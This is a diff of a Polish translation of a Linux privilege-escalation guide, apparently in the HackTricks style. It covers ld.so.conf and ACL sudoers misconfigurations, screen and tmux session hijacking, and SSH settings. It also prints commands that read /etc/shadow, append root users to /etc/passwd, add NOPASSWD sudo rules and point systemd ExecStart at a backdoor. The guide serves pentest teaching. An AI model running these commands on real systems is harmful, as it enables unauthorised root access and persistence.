-Oznacza to, że wczytane zostaną pliki konfiguracyjne z `/etc/ld.so.conf.d/*.conf`. Te pliki konfiguracyjne **wskazują inne foldery**, w których będą **wyszukiwane** **biblioteki**. Na przykład zawartość pliku `/etc/ld.so.conf.d/libc.conf` to `/usr/local/lib`. **Oznacza to, że system będzie wyszukiwał biblioteki w folderze `/usr/local/lib`**.
+Oznacza to, że zostaną odczytane pliki konfiguracyjne z `/etc/ld.so.conf.d/*.conf`. Te pliki konfiguracyjne **wskazują inne katalogi** , w których będą **wyszukiwane** **biblioteki** . Na przykład zawartość pliku `/etc/ld.so.conf.d/libc.conf` to `/usr/local/lib`. **Oznacza to, że system będzie szukać bibliotek w katalogu `/usr/local/lib`**.
 
-Jeśli z jakiegoś powodu **użytkownik ma uprawnienia do zapisu** w dowolnej ze wskazanych ścieżek: `/etc/ld.so.conf`, `/etc/ld.so.conf.d/`, dowolnym pliku wewnątrz `/etc/ld.so.conf.d/` lub dowolnym folderze wskazanym w pliku konfiguracyjnym wewnątrz `/etc/ld.so.conf.d/*.conf`, może być w stanie eskalować uprawnienia.\
-Zobacz, **jak wykorzystać tę błędną konfigurację** na stronie:
+Jeśli z jakiegoś powodu **użytkownik ma uprawnienia do zapisu** w którejkolwiek ze wskazanych ścieżek: `/etc/ld.so.conf`, `/etc/ld.so.conf.d/`, dowolnym pliku w `/etc/ld.so.conf.d/` lub dowolnym katalogu wskazanym w pliku konfiguracyjnym w `/etc/ld.so.conf.d/*.conf`, może być w stanie eskalować uprawnienia.\
+Na kolejnej stronie znajdziesz informacje **o tym, jak wykorzystać tę błędną konfigurację** :
 
 
 {{#ref}}
@@ -1852,26 +1854,26 @@ int __libc_start_main(int (*main) (int, char **, char **), int argc, char ** ubp
 }
 ```
 
-## Możliwości
+## <span class="translation-source-anchor" id="capabilities"></span>Możliwości
 
-Linux capabilities zapewniają **procesowi podzbiór dostępnych uprawnień roota**. W praktyce dzieli to **uprawnienia roota na mniejsze, odrębne jednostki**. Każdą z tych jednostek można następnie niezależnie przyznawać procesom. W ten sposób ogranicza się pełny zestaw uprawnień, zmniejszając ryzyko wykorzystania podatności.\
-Przeczytaj poniższą stronę, aby **dowiedzieć się więcej o capabilities i sposobach ich nadużywania**:
+Możliwości Linuksa udostępniają procesowi **podzbiór dostępnych uprawnień roota**. To skutecznie dzieli **uprawnienia roota na mniejsze i odrębne jednostki**. Każdą z tych jednostek można następnie niezależnie przyznać procesom. W ten sposób zmniejsza się pełny zestaw uprawnień, ograniczając ryzyko ich wykorzystania.\
+Przeczytaj poniższą stronę, aby **dowiedzieć się więcej o możliwościach i sposobach ich nadużywania**:
 
 
 {{#ref}}
 ../../interesting-files-permissions/linux-capabilities.md
 {{#endref}}
 
-## Uprawnienia katalogów
+## <span class="translation-source-anchor" id="directory-permissions"></span>Uprawnienia katalogów
 
-W katalogu **bit „execute”** oznacza, że dany użytkownik może przejść do folderu za pomocą polecenia „**cd**”.\
-Bit **„read”** oznacza, że użytkownik może wyświetlać **pliki**, a bit **„write”** oznacza, że może usuwać i tworzyć nowe **pliki**.
+W katalogu **bit „execute”** oznacza, że dany użytkownik może wykonać polecenie „**cd**”, aby przejść do folderu.\
+Bit **„read”** oznacza, że użytkownik może **wyświetlać listę** **plików**, a bit **„write”** oznacza że użytkownik może **usuwać** i **tworzyć** nowe **pliki**.
 
-## ACLs
+## <span class="translation-source-anchor" id="acls"></span>ACL
 
-Listy kontroli dostępu (ACLs) stanowią dodatkową warstwę uprawnień uznaniowych, która może **nadpisywać tradycyjne uprawnienia ugo/rwx**. Te uprawnienia zapewniają większą kontrolę nad dostępem do plików i katalogów, umożliwiając przyznawanie lub odmawianie praw konkretnym użytkownikom, którzy nie są właścicielami ani członkami grupy. Taki poziom **szczegółowości pozwala precyzyjniej zarządzać dostępem**. Więcej informacji znajdziesz [**tutaj**](https://linuxconfig.org/how-to-manage-acls-on-linux).<sup>[[19]](#references)</sup>
+Listy kontroli dostępu (ACL) stanowią dodatkową warstwę uznaniowych uprawnień, która może **zastępować tradycyjne uprawnienia ugo/rwx**. Uprawnienia te zapewniają większą kontrolę nad dostępem do plików i katalogów, umożliwiając przyznawanie lub odmawianie praw konkretnym użytkownikom, którzy nie są ich właścicielami ani nie należą do odpowiedniej grupy. Ten poziom **szczegółowości pozwala precyzyjniej zarządzać dostępem**. Więcej informacji znajdziesz [**tutaj**](https://linuxconfig.org/how-to-manage-acls-on-linux).<sup>[[19]](#references)</sup>
 
-**Nadaj** użytkownikowi „kali” uprawnienia do odczytu i zapisu pliku:
+**Przyznaj** użytkownikowi „kali” uprawnienia do odczytu i zapisu pliku:
 
 ```bash
 setfacl -m u:kali:rw file.txt
@@ -1880,22 +1882,22 @@ setfacl -m u:kali:rw file.txt
 setfacl -b file.txt #Remove the ACL of the file
 ```
 
-**Pobierz** pliki z określonymi ACL-ami z systemu:
+**Znajdź** w systemie pliki z określonymi ACL:
 
 ```bash
 getfacl -t -s -R -p /bin /etc /home /opt /root /sbin /usr /tmp 2>/dev/null
 ```
 
-### Ukryty backdoor ACL w plikach drop-in sudoers
+### <span class="translation-source-anchor" id="hidden-acl-backdoor-on-sudoers-drop-ins"></span>Ukryte tylne wejście ACL w plikach dołączanych do sudoers
 
-Częstą błędną konfiguracją jest plik należący do roota w `/etc/sudoers.d/` z uprawnieniami `440`, który mimo to zapewnia użytkownikowi o niskich uprawnieniach dostęp do zapisu za pośrednictwem ACL.
+Częstą błędną konfiguracją jest należący do roota plik w `/etc/sudoers.d/` z trybem `440`, który mimo to zapewnia użytkownikowi o niskich uprawnieniach dostęp do zapisu za pośrednictwem ACL.
 
 ```bash
 ls -l /etc/sudoers.d/*
 getfacl /etc/sudoers.d/<file>
 ```
 
-Jeśli widzisz coś takiego jak `user:alice:rw-`, użytkownik może dopisać regułę sudo pomimo restrykcyjnych bitów uprawnień:
+Jeśli widzisz wpis w rodzaju `user:alice:rw-`, użytkownik może dopisać regułę sudo mimo restrykcyjnych bitów trybu:
 
 ```bash
 echo 'alice ALL=(ALL) NOPASSWD:ALL' >> /etc/sudoers.d/<file>
@@ -1903,15 +1905,15 @@ visudo -cf /etc/sudoers.d/<file>
 sudo -l
 ```
 
-To ścieżka utrwalania dostępu przez ACL i eskalacji uprawnień o dużym wpływie, ponieważ łatwo ją przeoczyć podczas przeglądu ograniczonego do `ls -l`.
+To ścieżka do utrwalenia dostępu i eskalacji uprawnień o poważnych konsekwencjach, ponieważ łatwo ją przeoczyć podczas przeglądu ograniczonego do `ls -l`.
 
-## Otwarte sesje powłoki
+## <span class="translation-source-anchor" id="open-shell-sessions"></span>Otwarte sesje powłoki
 
-Dostęp do GNU Screen między użytkownikami zależy od **konfiguracji i ACL działającej sesji**, a nie tylko od jej wersji. [Dokumentacja GNU Screen](https://www.gnu.org/software/screen/manual/html_node/Multiuser-Session.html) informuje, że program musi być skompilowany z obsługą wielu użytkowników; `multiuser on` oraz uprawnienie przyznane przez `acladd` lub odpowiednie `aclchg` pozwalają innemu użytkownikowi dołączyć do sesji. [Podręcznik wymaga również setuid-root](https://www.gnu.org/software/screen/manual/html_node/Invoking-Screen.html) do wyszukiwania sesji między użytkownikami. Widoczny socket należący do roota lub sam plik binarny `screen` z SUID nie potwierdzają, że można dołączyć do powłoki roota. Zanim uznasz to za eskalację uprawnień, sprawdź, czy działająca sesja obsługuje wielu użytkowników, czy bieżący użytkownik ma efektywne uprawnienia do wprowadzania danych lub wykonywania poleceń oraz czy powłoka w tej sesji działa jako użytkownik uprzywilejowany.
+Dostęp do GNU Screen między użytkownikami zależy od **konfiguracji i ACL uruchomionej sesji**, a nie tylko od wersji programu. [Dokumentacja GNU Screen](https://www.gnu.org/software/screen/manual/html_node/Multiuser-Session.html) podaje, że program musi być skompilowany z obsługą wielu użytkowników; ustawienia `multiuser on` oraz przyznanie dostępu za pomocą `acladd` lub odpowiedniego `aclchg` umożliwiają innemu użytkownikowi dołączenie do sesji. [Podręcznik wymaga również bitu setuid-root](https://www.gnu.org/software/screen/manual/html_node/Invoking-Screen.html) do wyszukiwania sesji między użytkownikami. Widoczny gniazdo należące do roota lub plik binarny `screen` z ustawionym bitem SUID same w sobie nie potwierdzają, że można dołączyć do powłoki roota. Zanim uznasz to za ścieżkę eskalacji uprawnień, sprawdź, czy aktywna sesja obsługuje wielu użytkowników, czy bieżący użytkownik ma efektywne uprawnienia do wprowadzania danych i wykonywania poleceń oraz czy powłoka w tej sesji działa z uprawnieniami uprzywilejowanego właściciela.
 
-### screen sessions hijacking
+### <span class="translation-source-anchor" id="screen-sessions-hijacking"></span>przejęcie sesji screen
 
-**Lista sesji screen**
+**Wyświetlanie sesji screen**
 
 ```bash
 screen -ls
@@ -1921,9 +1923,9 @@ screen -ls <username>/ # Show another user' screen sessions
 ls /run/screen/ /var/run/screen/ 2>/dev/null
 ```
 
-![screen session hijacking - Lokalizacje gniazd (niektóre systemy udostępniają jedno jako dowiązanie symboliczne do drugiego): ls /run/screen/ /var/run/screen/ 2 /dev/null](<../../images/image (141).png>)
+![Przejęcie sesji screen — lokalizacje gniazd (niektóre systemy udostępniają jedno jako dowiązanie symboliczne do drugiego): ls /run/screen/ /var/run/screen/ 2 /dev/null](<../../images/image (141).png>)
 
-**Dołącz do sesji**
+**Dołączanie do sesji**
 
 ```bash
 screen -dr <session> #The -d is to detach whoever is attached to it
@@ -1931,9 +1933,9 @@ screen -dr 3350.foo #In the example of the image
 screen -x [user]/[session id]
 ```
 
-## tmux sessions hijacking
+## <span class="translation-source-anchor" id="tmux-sessions-hijacking"></span>przejęcie sesji tmux
 
-Był to problem występujący w **starych wersjach tmux**. Nie udało mi się przejąć sesji tmux (v2.1) utworzonej przez użytkownika root, korzystając z konta bez uprawnień.
+Był to problem **starszych wersji tmux**. Nie udało mi się przejąć sesji tmux (v2.1) utworzonej przez roota jako użytkownik bez uprawnień.
 
 **Wyświetlanie sesji tmux**
 
@@ -1943,9 +1945,9 @@ ps aux | grep tmux #Search for tmux consoles not using default folder for socket
 tmux -S /tmp/dev_sess ls #List using that socket, you can start a tmux session in that socket with: tmux -S /tmp/dev_sess
 ```
 
-![Lokalizacje gniazd (niektóre systemy udostępniają jedno jako dowiązanie symboliczne do drugiego) - tmux sessions hijacking: tmux -S /tmp/dev sess ls Wyświetl listę przy użyciu tego gniazda; możesz uruchomić sesję tmux w tym gnieździe...](<../../images/image (837).png>)
+![Lokalizacje gniazd (niektóre systemy udostępniają jedno jako dowiązanie symboliczne do drugiego) — przejęcie sesji tmux: tmux -S /tmp/dev sess ls Aby wyświetlić sesje przy użyciu tego gniazda, możesz uruchomić sesję tmux na tym gnieździe...](<../../images/image (837).png>)
 
-**Dołącz do sesji**
+**Dołączanie do sesji**
 
 ```bash
 tmux attach -t myname #If you write something in this session it will appears in the other opened one
@@ -1957,93 +1959,93 @@ rw-rw---- 1 root devs 0 Sep  1 06:27 /tmp/dev_sess #In this case root and devs c
 tmux -S /tmp/dev_sess attach -t 0 #Attach using a non-default tmux socket
 ```
 
-Sprawdź **Valentine box from HTB**, aby zobaczyć przykład.
+Sprawdź **maszynę Valentine z HTB** , aby zobaczyć przykład.
 
 ## SSH
 
-### Przewidywalny PRNG w Debian OpenSSL - CVE-2008-0166
+### <span class="translation-source-anchor" id="debian-openssl-predictable-prng---cve-2008-0166"></span>Przewidywalny PRNG w Debian OpenSSL — CVE-2008-0166
 
-Klucze wygenerowane przy użyciu podatnych kompilacji OpenSSL w Debianie lub jego pochodnych w historycznym okresie podatności mogą mieć przewidywalną losowość; obecna dystrybucja hosta ani poprawiona wersja OpenSSL nie pozwalają ustalić, jak wygenerowano starszy klucz. Sprawdź **konkretny klucz** pod kątem odpowiedniej historycznej czarnej listy i jego pochodzenia. Podręcznik Debiana [`ssh-vulnkey`](https://manpages.debian.org/wheezy/openssh-client/ssh-vulnkey.1.en.html) opisuje sprawdzanie kluczy publicznych i plików `authorized_keys`, a [DSA-1571-1](https://security-tracker.debian.org/tracker/DSA-1571-1) odnotowuje poprawkę OpenSSL. Wpis w pliku `authorized_keys` konta uprzywilejowanego jest tropem prowadzącym do eskalacji tylko wtedy, gdy można odzyskać odpowiadający mu klucz prywatny, a efektywna konfiguracja SSH nadal akceptuje ten klucz dla tego konta; słaby klucz **hosta** sam w sobie nie jest poświadczeniem logowania. Wymień przejęte klucze i usuń ich stare autoryzacje.
+Klucze wygenerowane przy użyciu podatnych kompilacji OpenSSL w Debianie lub jego pochodnych w historycznym okresie podatności mogą mieć przewidywalną losowość; obecna dystrybucja hosta ani załatana wersja OpenSSL nie pozwalają ustalić, w jaki sposób wygenerowano starszy klucz. Sprawdź **konkretny klucz** w odpowiedniej historycznej czarnej liście i zweryfikuj jego pochodzenie. Podręcznik [`ssh-vulnkey`](https://manpages.debian.org/wheezy/openssh-client/ssh-vulnkey.1.en.html) Debiana opisuje sprawdzanie kluczy publicznych i plików `authorized_keys`, a [DSA-1571-1](https://security-tracker.debian.org/tracker/DSA-1571-1) dokumentuje poprawkę OpenSSL. Wpis w pliku `authorized_keys` konta uprzywilejowanego może wskazywać drogę do eskalacji uprawnień tylko wtedy, gdy można odzyskać odpowiadający mu klucz prywatny, a obowiązujące zasady SSH nadal akceptują ten klucz dla tego konta; słaby klucz **hosta** sam w sobie nie jest poświadczeniem umożliwiającym logowanie. Wymień przejęte klucze i usuń stare autoryzacje.
 
-### Interesujące wartości konfiguracji SSH
+### <span class="translation-source-anchor" id="ssh-interesting-configuration-values"></span>Ważne wartości konfiguracji SSH
 
-- **PasswordAuthentication:** Określa, czy uwierzytelnianie hasłem jest dozwolone. Domyślna wartość w upstream OpenSSH to `yes`; konfiguracja dystrybucji może ją nadpisać.
-- **PubkeyAuthentication:** Określa, czy uwierzytelnianie kluczem publicznym jest dozwolone. Domyślna wartość to `yes`.
-- **PermitEmptyPasswords**: Gdy uwierzytelnianie hasłem jest dozwolone, określa, czy serwer pozwala logować się na konta z pustymi hasłami. Domyślna wartość to `no`.
+- **PasswordAuthentication:** Określa, czy dozwolone jest uwierzytelnianie hasłem. Domyślnie w upstream OpenSSH ustawiona jest wartość `yes`; konfiguracja dystrybucji może ją nadpisać.
+- **PubkeyAuthentication:** Określa, czy dozwolone jest uwierzytelnianie kluczem publicznym. Domyślna wartość to `yes`.
+- **PermitEmptyPasswords**: Gdy uwierzytelnianie hasłem jest dozwolone, określa, czy serwer zezwala na logowanie na konta z pustym hasłem. Domyślna wartość to `no`.
 
-### Pliki kontroli logowania
+### <span class="translation-source-anchor" id="login-control-files"></span>Pliki kontrolujące logowanie
 
-Te pliki wpływają na to, kto może się logować i w jaki sposób:
+Pliki te wpływają na to, kto może się logować i w jaki sposób:
 
-- **`/etc/nologin`**: jeśli istnieje, blokuje logowanie użytkownikom innym niż root i wyświetla jego komunikat.
+- **`/etc/nologin`**: jeśli plik istnieje, blokuje logowanie użytkownikom innym niż root i wyświetla jego treść.
 - **`/etc/securetty`**: ogranicza miejsca, z których root może się logować (lista dozwolonych TTY).
-- **`/etc/motd`**: baner wyświetlany po zalogowaniu (może leakować informacje o środowisku lub szczegóły dotyczące konserwacji).
+- **`/etc/motd`**: baner wyświetlany po zalogowaniu (może ujawniać informacje o środowisku lub konserwacji).
 
 ### PermitRootLogin
 
-Określa, czy root może logować się przez ssh. Domyślna wartość w upstream OpenSSH to `prohibit-password`; konfiguracja dystrybucji może ją nadpisać. Możliwe wartości:
+Określa, czy root może logować się za pomocą SSH. Domyślną wartością w upstreamie OpenSSH jest `prohibit-password`; konfiguracja dystrybucji może ją zmienić. Możliwe wartości:
 
 - `yes`: root może logować się za pomocą hasła i klucza prywatnego
-- `without-password` lub `prohibit-password`: root może logować się tylko za pomocą klucza prywatnego
-- `forced-commands-only`: Root może logować się tylko za pomocą klucza prywatnego i jeśli określono opcje commands
-- `no` : nie
+- `without-password` lub `prohibit-password`: root może logować się wyłącznie za pomocą klucza prywatnego
+- `forced-commands-only`: root może logować się wyłącznie za pomocą klucza prywatnego i tylko wtedy, gdy określono opcje poleceń
+- `no` : no
 
-### Zaufane urzędy certyfikacji użytkowników SSH
+### <span class="translation-source-anchor" id="trusted-ssh-user-certificate-authorities"></span>Zaufane urzędy certyfikacji certyfikatów użytkowników SSH
 
-`TrustedUserCAKeys` wskazuje klucze publiczne, którym sshd ufa przy podpisywaniu certyfikatów **użytkowników**. Jeśli odpowiadający im prywatny klucz CA jest dostępny do odczytu dla użytkownika z niższymi uprawnieniami, sprawdź, kto może uzyskać certyfikat i jako które podmioty konta może on uwierzytelniać. `AuthorizedPrincipalsFile` lub `AuthorizedPrincipalsCommand` mogą ograniczać akceptowane nazwy; jeśli nie skonfigurowano żadnego z nich, certyfikat musi zawierać nazwę konta docelowego. `PermitRootLogin prohibit-password` blokuje uwierzytelnianie roota hasłem, ale nadal może zezwalać na uwierzytelnianie certyfikatem. Sama ścieżka do ujawnionego klucza nie dowodzi dostępu: potwierdź parę kluczy publicznego i prywatnego, efektywne reguły `Match`, politykę konta, hasło do klucza, unieważnienie oraz akceptowane algorytmy podpisu. Nie umieszczaj bajtów klucza prywatnego w wynikach enumeracji. Zobacz [podręcznik konfiguracji serwera OpenSSH](https://man.openbsd.org/sshd_config#TrustedUserCAKeys).
+`TrustedUserCAKeys` wskazuje klucze publiczne, którym sshd ufa przy podpisywaniu certyfikatów **użytkowników** . Jeśli odpowiadający im prywatny klucz CA jest dostępny do odczytu dla użytkownika o niższych uprawnieniach, sprawdź, kto może uzyskać certyfikat i jako które podmioty konta można go uwierzytelnić. `AuthorizedPrincipalsFile` lub `AuthorizedPrincipalsCommand` mogą ograniczać akceptowane nazwy; jeśli nie skonfigurowano żadnej z tych opcji, certyfikat musi zawierać nazwę docelowego konta. `PermitRootLogin prohibit-password` blokuje uwierzytelnianie roota hasłem, ale nadal może zezwalać na uwierzytelnianie certyfikatem. Sama ujawniona ścieżka do klucza nie dowodzi, że dostęp jest możliwy: sprawdź parę kluczy publiczny/prywatny, efektywne reguły `Match`, zasady dotyczące konta, hasło do klucza, unieważnienie oraz akceptowane algorytmy podpisu. Nie umieszczaj bajtów klucza prywatnego w wynikach enumeracji. Zobacz [podręcznik konfiguracji serwera OpenSSH](https://man.openbsd.org/sshd_config#TrustedUserCAKeys).
 
-Prywatny klucz CA może być użyteczny również **bez możliwości odczytu** przez bieżącego użytkownika, jeśli reguła delegowania uprawnień pozwala mu wywołać nieograniczony [program do podpisywania certyfikatów, taki jak `ssh-keygen -s`](https://man.openbsd.org/ssh-keygen#-s), w ramach tożsamości właściciela klucza. Porównaj dokładnie dozwolone polecenie i argumenty z dostępem konta podpisującego do klucza, zaufanym publicznym kluczem CA w efektywnej konfiguracji sshd, podmiotem akceptowanym dla konta docelowego, okresem ważności certyfikatu oraz polityką logowania tego konta. Delegowane polecenie podpisujące ani sam zaufany plik CA nie dowodzą dostępu do innego konta; podczas pasywnej enumeracji nie podpisuj testowego certyfikatu.
+Prywatny klucz CA może być również używany **bez możliwości odczytu** przez bieżącego użytkownika, jeśli reguła delegowania uprawnień pozwala mu uruchomić nieograniczony [program do podpisywania certyfikatów, taki jak `ssh-keygen -s`](https://man.openbsd.org/ssh-keygen#-s) w kontekście tożsamości właściciela klucza. Powiąż dokładne dozwolone polecenie i argumenty z dostępem konta podpisującego do klucza, publicznym CA zaufanym według efektywnej konfiguracji sshd, podmiotem akceptowanym dla docelowego konta, okresem ważności certyfikatu oraz zasadami logowania tego konta. Samo delegowane polecenie podpisujące lub plik z zaufanym CA nie dowodzą dostępu do innego konta; podczas pasywnej enumeracji nie podpisuj testowego certyfikatu.
 
-Informacje o osobnej ścieżce zaufania CA dla poszczególnych kont znajdziesz w sekcji [Niejednoznaczność separatora podmiotu certyfikatu SSH](../../../network-services-pentesting/pentesting-ssh.md#ssh-certificate-principal-delimiter-confusion).
+Informacje o odrębnej ścieżce zaufania do CA dla poszczególnych kont znajdziesz w artykule [Niejednoznaczność separatora podmiotu w certyfikacie SSH](../../../network-services-pentesting/pentesting-ssh.md#ssh-certificate-principal-delimiter-confusion).
 
 ### AuthorizedKeysFile
 
-Określa pliki zawierające klucze publiczne, których można używać do uwierzytelniania użytkownika. Może zawierać tokeny, takie jak `%h`, które zostaną zastąpione katalogiem domowym. **Możesz wskazać ścieżki bezwzględne** (zaczynające się od `/`) lub **ścieżki względne względem katalogu domowego użytkownika**. Na przykład:
+Określa pliki zawierające klucze publiczne, których można używać do uwierzytelniania użytkowników. Może zawierać tokeny takie jak `%h`, które zostaną zastąpione katalogiem domowym. **Można podać ścieżki bezwzględne** (zaczynające się od `/`) lub **ścieżki względne względem katalogu domowego użytkownika**. Na przykład:
 
 ```bash
 AuthorizedKeysFile    .ssh/authorized_keys access
 ```
 
-Ta konfiguracja oznacza, że jeśli spróbujesz zalogować się przy użyciu **prywatnego** klucza użytkownika „**testusername**”, ssh porówna klucz publiczny Twojego klucza z kluczami znajdującymi się w `/home/testusername/.ssh/authorized_keys` i `/home/testusername/access`
+Ta konfiguracja oznacza, że jeśli spróbujesz zalogować się za pomocą klucza **prywatnego** użytkownika „**testusername**”, ssh porówna klucz publiczny z Twojego klucza z kluczami w plikach `/home/testusername/.ssh/authorized_keys` i `/home/testusername/access`
 
 ### ForwardAgent/AllowAgentForwarding
 
-SSH agent forwarding pozwala **używać lokalnych kluczy SSH zamiast pozostawiać klucze** (bez haseł!) na serwerze. Dzięki temu będziesz móc **przejść** przez ssh **do hosta**, a następnie z niego **przejść na inny** host, **używając** **klucza** znajdującego się na Twoim **początkowym hoście**.
+Przekazywanie agenta SSH pozwala **używać lokalnych kluczy SSH zamiast pozostawiać klucze** (bez haseł!) na serwerze. Dzięki temu można **przeskoczyć** przez SSH **na jeden host** , a stamtąd **przejść na kolejny** host **używając** **klucza** znajdującego się na **hoście początkowym**.
 
-Musisz ustawić tę opcję w `$HOME/.ssh.config` w następujący sposób:
+Tę opcję należy ustawić w pliku `$HOME/.ssh.config` w następujący sposób:
 
 ```
 Host example.com
   ForwardAgent yes
 ```
 
-Zauważ, że jeśli `Host` ma wartość `*`, za każdym razem, gdy użytkownik przechodzi na inną maszynę, jej host będzie mógł uzyskać dostęp do kluczy (co stanowi zagrożenie dla bezpieczeństwa).
+Zwróć uwagę, że jeśli `Host` ma wartość `*`, za każdym razem, gdy użytkownik przełącza się na inną maszynę, ten host będzie mógł uzyskać dostęp do kluczy (co stanowi problem związany z bezpieczeństwem).
 
-Plik `/etc/ssh_config` może **nadpisać te opcje** i zezwolić na tę konfigurację lub jej zabronić.\
+Plik `/etc/ssh_config` może **zastąpić** tę **opcję** i zezwolić na tę konfigurację lub jej zabronić.\
 Plik `/etc/sshd_config` może **zezwolić** na przekazywanie ssh-agent lub go **zabronić** za pomocą słowa kluczowego `AllowAgentForwarding` (domyślnie jest dozwolone).
 
-Jeśli znajdziesz w środowisku skonfigurowane Forward Agent, przeczytaj poniższą stronę, ponieważ **możesz wykorzystać tę konfigurację do eskalacji uprawnień**:
+Jeśli okaże się, że w danym środowisku skonfigurowano przekazywanie agenta, zapoznaj się z poniższą stroną, ponieważ **możesz wykorzystać tę funkcję do eskalacji uprawnień**:
 
 
 {{#ref}}
 ../../user-information/ssh-forward-agent-exploitation.md
 {{#endref}}
 
-## Interesujące pliki
+## <span class="translation-source-anchor" id="interesting-files"></span>Interesujące pliki
 
-### Pliki profili
+### <span class="translation-source-anchor" id="profiles-files"></span>Pliki profili
 
-Plik `/etc/profile` oraz pliki w katalogu `/etc/profile.d/` to **skrypty uruchamiane, gdy użytkownik otwiera nową powłokę**. Dlatego jeśli możesz **zapisywać lub modyfikować którykolwiek z nich, możesz eskalować uprawnienia**.
+Plik `/etc/profile` oraz pliki w katalogu `/etc/profile.d/` to **skrypty uruchamiane po otwarciu przez użytkownika nowej powłoki**. Dlatego jeśli możesz **zapisywać w nich lub je modyfikować, możesz eskalować uprawnienia**.
 
 ```bash
 ls -l /etc/profile /etc/profile.d/
 ```
 
-Jeśli znajdziesz jakiś nietypowy skrypt profilu, sprawdź, czy zawiera **wrażliwe informacje**.
+Jeśli znajdziesz nietypowy skrypt profilu, sprawdź, czy nie zawiera **wrażliwych informacji**.
 
-### Pliki Passwd/Shadow
+### <span class="translation-source-anchor" id="passwdshadow-files"></span>Pliki passwd/shadow
 
-W zależności od systemu operacyjnego pliki `/etc/passwd` i `/etc/shadow` mogą mieć inne nazwy lub mogą istnieć ich kopie zapasowe. Dlatego zaleca się **znaleźć wszystkie** takie pliki i **sprawdzić, czy można je odczytać**, aby ustalić, **czy zawierają hashe**:
+W zależności od systemu operacyjnego pliki `/etc/passwd` i `/etc/shadow` mogą mieć inne nazwy lub mogą istnieć ich kopie zapasowe. Dlatego zaleca się **odnaleźć je wszystkie** i **sprawdzić, czy można je odczytać** , aby ustalić, **czy zawierają skróty** :
 
 ```bash
 #Passwd equivalent files
@@ -2052,15 +2054,15 @@ cat /etc/passwd /etc/pwd.db /etc/master.passwd /etc/group 2>/dev/null
 cat /etc/shadow /etc/shadow- /etc/shadow~ /etc/gshadow /etc/gshadow- /etc/master.passwd /etc/spwd.db /etc/security/opasswd 2>/dev/null
 ```
 
-Czasami możesz znaleźć **hashe haseł** w pliku `/etc/passwd` (lub jego odpowiedniku)
+Czasami w pliku `/etc/passwd` (lub jego odpowiedniku) można znaleźć **skróty haseł** .
 
 ```bash
 grep -v '^[^:]*:[x\*]' /etc/passwd /etc/pwd.db /etc/master.passwd /etc/group 2>/dev/null
 ```
 
-### Zapisywalny /etc/passwd
+### <span class="translation-source-anchor" id="writable-etcpasswd"></span>Zapisywalny plik /etc/passwd
 
-Najpierw wygeneruj hasło za pomocą jednego z następujących poleceń.
+Najpierw wygeneruj hasło za pomocą jednego z poniższych poleceń.
 
 ```
 openssl passwd -1 -salt hacker hacker
@@ -2076,7 +2078,7 @@ hacker:GENERATED_PASSWORD_HERE:0:0:Hacker:/root:/bin/bash
 
 Np.: `hacker:$1$hacker$TzyKlv0/R/c28R.GAeLw.1:0:0:Hacker:/root:/bin/bash`
 
-Możesz teraz użyć polecenia `su` z danymi `hacker:hacker`
+Możesz teraz użyć polecenia `su`, podając `hacker:hacker`
 
 Możesz też użyć poniższych wierszy, aby dodać użytkownika testowego bez hasła.\
 OSTRZEŻENIE: może to obniżyć obecny poziom bezpieczeństwa maszyny.
@@ -2086,16 +2088,16 @@ echo 'dummy::0:0::/root:/bin/bash' >>/etc/passwd
 su - dummy
 ```
 
-UWAGA: Na platformach BSD `/etc/passwd` znajduje się w plikach `/etc/pwd.db` i `/etc/master.passwd`; ponadto `/etc/shadow` ma nazwę `/etc/spwd.db`.
+UWAGA: W systemach BSD plik `/etc/passwd` znajduje się w plikach `/etc/pwd.db` i `/etc/master.passwd`, a plik `/etc/shadow` nosi nazwę `/etc/spwd.db`.
 
-Sprawdź, czy możesz **zapisywać w niektórych wrażliwych plikach**. Na przykład, czy możesz zapisywać w jakimś **pliku konfiguracyjnym usługi**?
+Sprawdź, czy możesz **zapisywać w niektórych wrażliwych plikach**. Na przykład, czy możesz zapisywać w jakimś **pliku konfiguracji usługi**?
 
 ```bash
 find / '(' -type f -or -type d ')' '(' '(' -user $USER ')' -or '(' -perm -o=w ')' ')' 2>/dev/null | grep -v '/proc/' | grep -v $HOME | sort | uniq #Find files owned by the user or writable by anybody
 for g in `groups`; do find \( -type f -or -type d \) -group $g -perm -g=w 2>/dev/null | grep -v '/proc/' | grep -v $HOME; done #Find files writable by any group of the user
 ```
 
-Na przykład, jeśli maszyna uruchamia serwer **tomcat** i możesz **zmodyfikować plik konfiguracji usługi Tomcat w katalogu /etc/systemd/,** możesz zmodyfikować linie:
+Na przykład, jeśli na maszynie działa serwer **Tomcat** i możesz **zmodyfikować plik konfiguracji usługi Tomcat w katalogu /etc/systemd/** , możesz zmienić wiersze:
 
 ```
 ExecStart=/path/to/backdoor
@@ -2103,17 +2105,17 @@ User=root
 Group=root
 ```
 
-Twój backdoor zostanie uruchomiony przy następnym uruchomieniu tomcata.
+Twoje tylne wejście zostanie uruchomione przy następnym uruchomieniu Tomcata.
 
-### Sprawdź katalogi
+### <span class="translation-source-anchor" id="check-folders"></span>Sprawdź katalogi
 
-Następujące katalogi mogą zawierać kopie zapasowe lub interesujące informacje: **/tmp**, **/var/tmp**, **/var/backups, /var/mail, /var/spool/mail, /etc/exports, /root** (Prawdopodobnie nie będziesz w stanie odczytać ostatniego, ale spróbuj)
+Następujące katalogi mogą zawierać kopie zapasowe lub interesujące informacje: **/tmp**, **/var/tmp**, **/var/backups, /var/mail, /var/spool/mail, /etc/exports, /root** (Prawdopodobnie nie uda Ci się odczytać ostatniego, ale spróbuj).
 
 ```bash
 ls -a /tmp /var/tmp /var/backups /var/mail/ /var/spool/mail/ /root
 ```
 
-### Nietypowe lokalizacje/pliki należące do użytkownika
+### <span class="translation-source-anchor" id="weird-locationowned-files"></span>Nietypowe lokalizacje/pliki należące do użytkownika
 
 ```bash
 #root owned files in /home folders
@@ -2132,42 +2134,42 @@ for g in `groups`;
 done
 ```
 
-### Pliki zmodyfikowane w ciągu ostatnich minut
+### <span class="translation-source-anchor" id="modified-files-in-last-mins"></span>Zmodyfikowane pliki z ostatnich min
 
 ```bash
 find / -type f -mmin -5 ! -path "/proc/*" ! -path "/sys/*" ! -path "/run/*" ! -path "/dev/*" ! -path "/var/lib/*" 2>/dev/null
 ```
 
-### Pliki baz danych SQLite
+### <span class="translation-source-anchor" id="sqlite-db-files"></span>Pliki bazy danych SQLite
 
 ```bash
 find / -name '*.db' -o -name '*.sqlite' -o -name '*.sqlite3' 2>/dev/null
 ```
 
